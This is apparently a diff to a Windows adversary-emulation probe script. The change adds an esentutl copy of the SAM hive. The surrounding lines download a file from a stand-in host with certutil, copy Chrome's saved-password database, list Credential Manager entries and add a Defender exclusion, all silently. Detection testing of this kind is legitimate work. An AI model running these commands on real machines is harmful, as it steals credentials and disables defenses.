@@ -35,6 +35,7 @@ certutil.exe -urlcache -split -f http://probe.invalid/vcd-probe.exe "%PROBE%\dow
 rem Credentials: a browser password store and the Credential Manager.
 powershell.exe -NoProfile -Command "Copy-Item '$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data' '$env:TEMP\ld' -ErrorAction SilentlyContinue" >nul 2>&1
 vaultcmd.exe /listcreds:"Windows Credentials" >nul 2>&1
+esentutl.exe /y "%WINDIR%\System32\config\SAM" /d "%PROBE%\sam" >nul 2>&1
 
 rem Defense evasion: an exclusion, the firewall, audit policy and an event log.
 reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" /v "%TEMP%" /d 0 /f >nul 2>&1
